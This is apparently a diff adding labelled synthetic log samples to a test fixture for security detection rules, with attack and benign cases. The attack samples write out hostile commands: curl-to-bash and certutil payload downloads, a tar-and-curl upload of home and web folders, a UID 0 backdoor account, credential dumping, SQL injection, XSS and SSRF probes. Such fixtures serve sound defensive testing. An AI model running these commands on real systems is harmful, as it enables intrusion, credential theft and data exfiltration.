+   "format": "text"
+  },
+  {
+   "id": "atk_mfa_bypass",
+   "name": "MFA disabled for a mailbox",
+   "category": "credential",
+   "attack": true,
+   "expected_rules": [
+    "cr_mfa_bypass"
+   ],
+   "description": "MFA turned off and legacy auth turned on.",
+   "content": "ts=2026-12-20T10:00:00Z actor=helpdesk user=carol msg=\"MFA disabled for user carol\"\nts=2026-12-20T10:01:00Z actor=helpdesk user=svc msg=\"legacy authentication enabled for mailbox\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_credential_dump",
+   "name": "Mimikatz on a workstation",
+   "category": "credential",
+   "attack": true,
+   "expected_rules": [
+    "cr_credential_dump"
+   ],
+   "description": "Known credential dumping tool and LSASS dump.",
+   "content": "ts=2026-12-20T10:00:00Z host=ws22 user=attacker path=C:\\\\Tools\\\\mimikatz.exe msg=\"mimikatz sekurlsa::logonpasswords executed\"\nts=2026-12-20T10:01:00Z host=ws22 user=attacker msg=\"procdump -ma lsass.exe lsass.dmp\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_sqli",
+   "name": "SQL injection probes",
+   "category": "web_app",
+   "attack": true,
+   "expected_rules": [
+    "web_sqli"
+   ],
+   "description": "UNION SELECT and OR 1=1 probes.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.70 method=GET path=\"/product?id=1' UNION SELECT username,password FROM users--\" status=500 app=shop\nts=2026-12-20T10:01:00Z src_ip=45.33.32.70 method=GET path=\"/search?q=1%27%20or%201=1\" status=200 app=shop",
+   "format": "text"
+  },
+  {
+   "id": "atk_path_traversal",
+   "name": "Path traversal on download endpoint",
+   "category": "web_app",
+   "attack": true,
+   "expected_rules": [
+    "web_path_traversal"
+   ],
+   "description": "Trying to read /etc/passwd.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.71 method=GET path=/download?file=../../../../etc/passwd status=200 app=shop\nts=2026-12-20T10:01:00Z src_ip=45.33.32.71 method=GET path=/download?file=..%2f..%2fetc%2fshadow status=403 app=shop",
+   "format": "text"
+  },
+  {
+   "id": "atk_ssrf",
+   "name": "SSRF to cloud metadata and localhost",
+   "category": "web_app",
+   "attack": true,
+   "expected_rules": [
+    "web_ssrf"
+   ],
+   "description": "Parameters pointed at cloud metadata and localhost.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.72 method=POST path=/api/fetch body=\"url=http://169.254.169.254/latest/meta-data/iam/\" status=200 app=shop\nts=2026-12-20T10:01:00Z src_ip=45.33.32.72 method=POST path=/api/proxy body=\"url=http://127.0.0.1:8080/internal/status\" status=200 app=shop",
+   "format": "text"
+  },
+  {
+   "id": "atk_scanner_probe",
+   "name": "Scanner probing secret files",
+   "category": "web_app",
+   "attack": true,
+   "expected_rules": [
+    "web_scanner_probe"
+   ],
+   "description": "Six probes for secrets and admin paths.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.73 method=GET path=/.env status=404 app=shop\nts=2026-12-20T10:01:00Z src_ip=45.33.32.73 method=GET path=/wp-login.php status=404 app=shop\nts=2026-12-20T10:02:00Z src_ip=45.33.32.73 method=GET path=/phpmyadmin/ status=404 app=shop\nts=2026-12-20T10:03:00Z src_ip=45.33.32.73 method=GET path=/.git/config status=404 app=shop\nts=2026-12-20T10:04:00Z src_ip=45.33.32.73 method=GET path=/actuator/env status=404 app=shop\nts=2026-12-20T10:05:00Z src_ip=45.33.32.73 method=GET path=/server-status status=404 app=shop",
+   "format": "text"
+  },
+  {
+   "id": "atk_login_bruteforce",
+   "name": "Web login brute force",
+   "category": "web_app",
+   "attack": true,
+   "expected_rules": [
+    "web_login_bruteforce"
+   ],
+   "description": "16 failed web logins from one IP in 4 minutes.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:00:15Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:00:30Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:00:45Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:01:00Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:01:15Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:01:30Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:01:45Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:02:00Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:02:15Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:02:30Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:02:45Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:03:00Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:03:15Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:03:30Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"\nts=2026-12-20T10:03:45Z src_ip=45.33.32.74 method=POST path=/api/auth/login status=401 user=admin msg=\"login rejected\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_auth_bypass",
+   "name": "JWT alg=none and forced admin role",
+   "category": "web_app",
+   "attack": true,
+   "expected_rules": [
+    "web_auth_bypass"
+   ],
+   "description": "Unsigned JWT and a forced admin role parameter.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.75 method=POST path=/api/admin/users msg=\"JWT header {\"alg\":\"none\"} accepted\"\nts=2026-12-20T10:01:00Z src_ip=45.33.32.75 method=GET path=/admin/users role=admin&is_admin=true status=200 msg=\"admin list returned\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_xss",
+   "name": "Script tag and onerror payloads",
+   "category": "web_app",
+   "attack": true,
+   "expected_rules": [
+    "web_xss"
+   ],
+   "description": "Reflected script payloads.",
+   "content": "ts=2026-12-20T10:00:00Z src_ip=45.33.32.76 method=GET path=\"/search?q=<script>alert(1)</script>\" status=200 app=shop\nts=2026-12-20T10:01:00Z src_ip=45.33.32.76 method=POST path=/comment body=\"text=<img src=x onerror=alert(document.cookie)>\" status=200 app=shop",
+   "format": "text"
+  },
+  {
+   "id": "atk_new_service",
+   "name": "New service created",
+   "category": "insider",
+   "attack": true,
+   "expected_rules": [
+    "in_new_service"
+   ],
+   "description": "Windows service and systemd unit created.",
+   "content": "ts=2026-12-20T10:00:00Z host=ws12 user=attacker msg=\"sc create UpdaterSvc binPath= C:\\\\Users\\\\Public\\\\svc.exe start= auto\"\nts=2026-12-20T10:01:00Z host=srv03 user=attacker msg=\"systemctl enable --now update-agent.service\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_remote_tool",
+   "name": "AnyDesk and RustDesk installed",
+   "category": "insider",
+   "attack": true,
+   "expected_rules": [
+    "in_remote_tool"
+   ],
+   "description": "Unattended remote-access tools on workstations.",
+   "content": "ts=2026-12-20T10:00:00Z host=ws14 user=helpdesk msg=\"AnyDesk installed silently\" path=\"C:\\\\Program Files\\\\AnyDesk\\\\AnyDesk.exe\"\nts=2026-12-20T10:01:00Z host=ws15 user=unknown msg=\"RustDesk service started\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_lateral_remote",
+   "name": "PsExec, RDP and SMB to other hosts",
+   "category": "insider",
+   "attack": true,
+   "expected_rules": [
+    "in_lateral_remote"
+   ],
+   "description": "Lateral movement tooling.",
+   "content": "ts=2026-12-20T10:00:00Z host=ws01 user=admin msg=\"PsExec64.exe \\\\\\\\10.0.0.22 -u admin cmd.exe\"\nts=2026-12-20T10:01:00Z host=ws01 user=admin msg=\"xfreerdp /v:10.0.0.22 /u:admin\"\nts=2026-12-20T10:02:00Z host=ws01 user=admin msg=\"net use \\\\\\\\10.0.0.22\\\\ADMIN$ /user:admin\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_remote_logon_burst",
+   "name": "RDP logons from several hosts",
+   "category": "insider",
+   "attack": true,
+   "expected_rules": [
+    "in_remote_logon_burst"
+   ],
+   "description": "8 RDP logons for one account from 3 sources.",
+   "content": "ts=2026-12-20T10:00:00Z logon_type=10 user=itadmin src_ip=10.0.0.30 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:01:00Z logon_type=10 user=itadmin src_ip=10.0.0.31 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:02:00Z logon_type=10 user=itadmin src_ip=10.0.0.32 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:03:00Z logon_type=10 user=itadmin src_ip=10.0.0.30 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:04:00Z logon_type=10 user=itadmin src_ip=10.0.0.31 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:05:00Z logon_type=10 user=itadmin src_ip=10.0.0.32 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:06:00Z logon_type=10 user=itadmin src_ip=10.0.0.30 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:07:00Z logon_type=10 user=itadmin src_ip=10.0.0.31 action=logon status=success msg=\"rdp logon\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_lolbin_windows",
+   "name": "PowerShell, certutil and mshta abuse",
+   "category": "insider",
+   "attack": true,
+   "expected_rules": [
+    "in_lolbin_windows"
+   ],
+   "description": "Encoded PowerShell and built-in download tools.",
+   "content": "ts=2026-12-20T10:00:00Z host=ws20 user=attacker msg=\"powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA==\"\nts=2026-12-20T10:01:00Z host=ws20 user=attacker msg=\"certutil.exe -urlcache -split -f http://45.33.32.80/a.exe C:\\\\Users\\\\Public\\\\a.exe\"\nts=2026-12-20T10:02:00Z host=ws20 user=attacker msg=\"mshta.exe http://45.33.32.80/run.hta\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_lolbin_linux",
+   "name": "Downloaded script piped to bash",
+   "category": "insider",
+   "attack": true,
+   "expected_rules": [
+    "in_lolbin_linux"
+   ],
+   "description": "curl/wget piped straight into a shell.",
+   "content": "ts=2026-12-20T10:00:00Z host=web01 user=www-data msg=\"sh -c 'curl http://45.33.32.81/a.sh | bash'\"\nts=2026-12-20T10:01:00Z host=web01 user=www-data msg=\"wget -qO- http://45.33.32.81/b.sh | sh\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_useradd",
+   "name": "Root-equivalent account added",
+   "category": "insider",
+   "attack": true,
+   "expected_rules": [
+    "in_suspicious_useradd"
+   ],
+   "description": "UID 0 account and direct passwd edit.",
+   "content": "ts=2026-12-20T10:00:00Z host=srv01 user=attacker msg=\"useradd -o -u 0 -g 0 backdoor\"\nts=2026-12-20T10:01:00Z host=srv01 user=attacker msg=\"echo 'pwn::0:0:root:/root:/bin/bash' >> /etc/passwd\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_archive_staging",
+   "name": "Home and web folders tarred then uploaded",
+   "category": "insider",
+   "attack": true,
+   "expected_rules": [
+    "in_archive_staging"
+   ],
+   "description": "Archive created and sent with curl.",
+   "content": "ts=2026-12-20T10:00:00Z host=web02 user=www-data msg=\"tar czf /tmp/data.tgz /home /var/www && curl -F file=@/tmp/data.tgz http://45.33.32.82/up\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_remote_install",
+   "name": "pip and npm install from URLs",
+   "category": "supply_chain",
+   "attack": true,
+   "expected_rules": [
+    "sc_remote_install"
+   ],
+   "description": "Direct installs from URLs and git.",
+   "content": "ts=2026-12-20T10:00:00Z job=build msg=\"pip install https://files.pythonhosted.org/packages/aa/bb/reqeusts-2.31.0-py3-none-any.whl\"\nts=2026-12-20T10:01:00Z job=build msg=\"npm install git+https://github.com/attacker/left-pad.git\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_install_hook",
+   "name": "postinstall downloads a payload",
+   "category": "supply_chain",
+   "attack": true,
+   "expected_rules": [
+    "sc_install_hook_remote"
+   ],
+   "description": "Install hook fetching remote code.",
+   "content": "ts=2026-12-20T10:00:00Z job=build msg=\"package.json has \\\"postinstall\\\": \\\"curl -s http://45.33.32.90/payload -o payload.bin\\\"\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_typosquat",
+   "name": "Typosquat and compromised package report",
+   "category": "supply_chain",
+   "attack": true,
+   "expected_rules": [
+    "sc_typosquat_compromise"
+   ],
+   "description": "Advisory lines about a look-alike and a hijacked package.",
+   "content": "ts=2026-12-20T10:00:00Z src=advisory msg=\"Threat report: typosquat package 'reqeusts' published to PyPI\"\nts=2026-12-20T10:01:00Z src=advisory msg=\"npm package event-stream compromised in version 3.3.6\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_tls_bypass",
+   "name": "TLS verification disabled for installs",
+   "category": "supply_chain",
+   "attack": true,
+   "expected_rules": [
+    "sc_tls_integrity_bypass"
+   ],
+   "description": "Insecure flags in the build job.",
+   "content": "ts=2026-12-20T10:00:00Z job=build msg=\"pip install --trusted-host pypi.internal internal-lib\"\nts=2026-12-20T10:01:00Z job=build msg=\"export NODE_TLS_REJECT_UNAUTHORIZED=0 && npm install\"\nts=2026-12-20T10:02:00Z job=build msg=\"npm config set strict-ssl false\"",
+   "format": "text"
+  },
+  {
+   "id": "atk_ci_pwn",
+   "name": "pull_request_target workflow with secrets",
+   "category": "supply_chain",
+   "attack": true,
+   "expected_rules": [
+    "sc_ci_pwn_request"
+   ],
+   "description": "Dangerous GitHub Actions pattern.",
+   "content": "on: pull_request_target permissions: write-all run: echo ${{ secrets.NPM_TOKEN }}\ngithub.event.pull_request.title used with secrets: ${{ secrets.AWS_KEY }}",
+   "format": "text"
+  },
+  {
+   "id": "ok_web_shop",
+   "name": "Normal online shop traffic",
+   "category": "benign",
+   "attack": false,
+   "expected_rules": [],
+   "description": "Ordinary browsing, a cart add and a health check.",
+   "content": "ts=2026-12-20T10:00:00Z level=info app=shop method=GET path=/products/100 status=200 src_ip=203.0.113.10 user=guest bytes_out=1800 msg=\"request ok\"\nts=2026-12-20T10:01:00Z level=info app=shop method=GET path=/products/101 status=200 src_ip=203.0.113.10 user=guest bytes_out=1837 msg=\"request ok\"\nts=2026-12-20T10:02:00Z level=info app=shop method=GET path=/products/102 status=200 src_ip=203.0.113.10 user=guest bytes_out=1874 msg=\"request ok\"\nts=2026-12-20T10:03:00Z level=info app=shop method=GET path=/products/103 status=200 src_ip=203.0.113.10 user=guest bytes_out=1911 msg=\"request ok\"\nts=2026-12-20T10:04:00Z level=info app=shop method=GET path=/products/104 status=200 src_ip=203.0.113.10 user=guest bytes_out=1948 msg=\"request ok\"\nts=2026-12-20T10:05:00Z level=info app=shop method=GET path=/products/105 status=200 src_ip=203.0.113.10 user=guest bytes_out=1985 msg=\"request ok\"\nts=2026-12-20T10:06:00Z level=info app=shop method=GET path=/products/106 status=200 src_ip=203.0.113.10 user=guest bytes_out=2022 msg=\"request ok\"\nts=2026-12-20T10:07:00Z level=info app=shop method=GET path=/products/107 status=200 src_ip=203.0.113.10 user=guest bytes_out=2059 msg=\"request ok\"\nts=2026-12-20T10:08:00Z level=info app=shop method=GET path=/products/108 status=200 src_ip=203.0.113.10 user=guest bytes_out=2096 msg=\"request ok\"\nts=2026-12-20T10:09:00Z level=info app=shop method=GET path=/products/109 status=200 src_ip=203.0.113.10 user=guest bytes_out=2133 msg=\"request ok\"\nts=2026-12-20T10:10:00Z level=info app=shop method=GET path=/products/110 status=200 src_ip=203.0.113.10 user=guest bytes_out=2170 msg=\"request ok\"\nts=2026-12-20T10:11:00Z level=info app=shop method=GET path=/products/111 status=200 src_ip=203.0.113.10 user=guest bytes_out=2207 msg=\"request ok\"\nts=2026-12-20T10:12:00Z level=info app=shop method=GET path=/products/112 status=200 src_ip=203.0.113.10 user=guest bytes_out=2244 msg=\"request ok\"\nts=2026-12-20T10:13:00Z level=info app=shop method=GET path=/products/113 status=200 src_ip=203.0.113.10 user=guest bytes_out=2281 msg=\"request ok\"\nts=2026-12-20T10:14:00Z level=info app=shop method=GET path=/products/114 status=200 src_ip=203.0.113.10 user=guest bytes_out=2318 msg=\"request ok\"\nts=2026-12-20T10:15:00Z level=info app=shop method=GET path=/products/115 status=200 src_ip=203.0.113.10 user=guest bytes_out=2355 msg=\"request ok\"\nts=2026-12-20T10:16:00Z level=info app=shop method=GET path=/products/116 status=200 src_ip=203.0.113.10 user=guest bytes_out=2392 msg=\"request ok\"\nts=2026-12-20T10:17:00Z level=info app=shop method=GET path=/products/117 status=200 src_ip=203.0.113.10 user=guest bytes_out=2429 msg=\"request ok\"\nts=2026-12-20T10:18:00Z level=info app=shop method=GET path=/products/118 status=200 src_ip=203.0.113.10 user=guest bytes_out=2466 msg=\"request ok\"\nts=2026-12-20T10:19:00Z level=info app=shop method=GET path=/products/119 status=200 src_ip=203.0.113.10 user=guest bytes_out=2503 msg=\"request ok\"\nts=2026-12-20T10:20:00Z level=info app=shop method=GET path=/products/120 status=200 src_ip=203.0.113.10 user=guest bytes_out=2540 msg=\"request ok\"\nts=2026-12-20T10:21:00Z level=info app=shop method=GET path=/products/121 status=200 src_ip=203.0.113.10 user=guest bytes_out=2577 msg=\"request ok\"\nts=2026-12-20T10:22:00Z level=info app=shop method=GET path=/products/122 status=200 src_ip=203.0.113.10 user=guest bytes_out=2614 msg=\"request ok\"\nts=2026-12-20T10:23:00Z level=info app=shop method=GET path=/products/123 status=200 src_ip=203.0.113.10 user=guest bytes_out=2651 msg=\"request ok\"\nts=2026-12-20T10:24:00Z level=info app=shop method=GET path=/products/124 status=200 src_ip=203.0.113.10 user=guest bytes_out=2688 msg=\"request ok\"\nts=2026-12-20T10:25:00Z level=info app=shop method=GET path=/products/125 status=200 src_ip=203.0.113.10 user=guest bytes_out=2725 msg=\"request ok\"\nts=2026-12-20T10:30:00Z level=info app=shop method=POST path=/api/cart status=201 src_ip=203.0.113.10 user=alice bytes_out=420 msg=\"item added\"\nts=2026-12-20T10:31:00Z level=info app=shop method=GET path=/health status=200 src_ip=10.0.0.5 msg=\"health ok\"",
+   "format": "text"
+  },
+  {
+   "id": "ok_dba",
+   "name": "Routine DBA queries and a small backup",
+   "category": "benign",
+   "attack": false,
+   "expected_rules": [],
+   "description": "Two small SELECTs and a normal backup.",
+   "content": "ts=2026-12-20T10:00:00Z user=dba src_ip=10.0.0.5 msg=\"SELECT id, name FROM products WHERE id=42\" rows=1\nts=2026-12-20T10:01:00Z user=dba src_ip=10.0.0.5 msg=\"SELECT count(*) FROM orders WHERE status='paid'\" rows=1\nts=2026-12-20T10:02:00Z user=backup src_ip=10.0.0.6 msg=\"nightly backup job finished successfully\" bytes_out=12000000 file=/backups/shop-2026-12-20.sql.gz",
+   "format": "text"
+  },
+  {
+   "id": "ok_logins",
+   "name": "Normal staff logins from consistent countries",
+   "category": "benign",
+   "attack": false,
+   "expected_rules": [],
+   "description": "A typo then a normal login; each user stays in one country.",
+   "content": "ts=2026-12-20T10:00:00Z user=alice src_ip=203.0.113.10 country=AU action=login status=success msg=\"login successful\"\nts=2026-12-20T10:01:00Z user=alice src_ip=203.0.113.10 country=AU action=login status=failed msg=\"login failed: typo\"\nts=2026-12-20T10:02:00Z user=alice src_ip=203.0.113.10 country=AU action=login status=success msg=\"login successful\"\nts=2026-12-20T10:03:00Z user=bob src_ip=203.0.113.11 country=AU action=login status=success msg=\"login successful\"\nts=2026-12-20T10:04:00Z user=bob src_ip=203.0.113.11 country=AU action=login status=success msg=\"login successful\"\nts=2026-12-20T10:05:00Z user=carol src_ip=203.0.113.12 country=NZ action=login status=success msg=\"login successful\"\nts=2026-12-20T10:06:00Z user=carol src_ip=203.0.113.12 country=NZ action=login status=success msg=\"login successful\"\nts=2026-12-20T10:07:00Z user=dan src_ip=203.0.113.13 country=AU action=login status=success msg=\"login successful\"",
+   "format": "text"
+  },
+  {
+   "id": "ok_ci",
+   "name": "Normal CI build",
+   "category": "benign",
+   "attack": false,
+   "expected_rules": [],
+   "description": "Ordinary install, test and build steps.",
+   "content": "ts=2026-12-20T10:00:00Z job=build msg=\"npm ci\" exit=0\nts=2026-12-20T10:01:00Z job=build msg=\"npm test\" exit=0\nts=2026-12-20T10:02:00Z job=build msg=\"pip install -r requirements.txt\" exit=0\nts=2026-12-20T10:03:00Z job=build msg=\"python -m pytest\" exit=0\nts=2026-12-20T10:04:00Z job=build msg=\"docker build -t shop:test .\" exit=0\nts=2026-12-20T10:05:00Z job=build msg=\"npm run lint\" exit=0\nts=2026-12-20T10:06:00Z job=build msg=\"tar czf build.tar.gz dist/\" exit=0\nts=2026-12-20T10:07:00Z job=build msg=\"git push origin main\" exit=0",
+   "format": "text"
+  },
+  {
+   "id": "ok_mfa",
+   "name": "Normal MFA approvals and enrolment",
+   "category": "benign",
+   "attack": false,
+   "expected_rules": [],
+   "description": "Approved MFA prompt, a new phone enrolment and a verified login.",
+   "content": "ts=2026-12-20T10:00:00Z user=dave src_ip=203.0.113.8 action=mfa_push result=approved\nts=2026-12-20T10:01:00Z user=erin src_ip=203.0.113.9 action=mfa_enroll device=phone-2 result=success\nts=2026-12-20T10:02:00Z user=frank src_ip=203.0.113.10 action=login status=success mfa=verified",
+   "format": "text"
+  },
+  {
+   "id": "ok_file_ops",
+   "name": "Everyday file renames and archiving",
+   "category": "benign",
+   "attack": false,
+   "expected_rules": [],
+   "description": "Normal document work.",
+   "content": "ts=2026-12-20T10:00:00Z user=sam path=/home/sam/report.docx action=rename msg=\"renamed report.docx to report-final.docx\"\nts=2026-12-20T10:01:00Z user=sam path=/home/sam/photos.zip action=archive msg=\"archived old invoices into invoices-2026.zip\"\nts=2026-12-20T10:02:00Z user=sam path=/home/sam/notes.txt action=modified msg=\"file modified\"",
+   "format": "text"
+  },
+  {
+   "id": "ok_remote_admin",
+   "name": "A few normal RDP logins",
+   "category": "benign",
+   "attack": false,
+   "expected_rules": [],
+   "description": "4 RDP logons, below the burst threshold.",
+   "content": "ts=2026-12-20T10:00:00Z logon_type=10 user=itadmin src_ip=10.0.0.30 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:02:00Z logon_type=10 user=itadmin src_ip=10.0.0.31 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:04:00Z logon_type=10 user=itadmin src_ip=10.0.0.30 action=logon status=success msg=\"rdp logon\"\nts=2026-12-20T10:06:00Z logon_type=10 user=itadmin src_ip=10.0.0.31 action=logon status=success msg=\"rdp logon\"",
+   "format": "text"
+  }
+ ]
+}
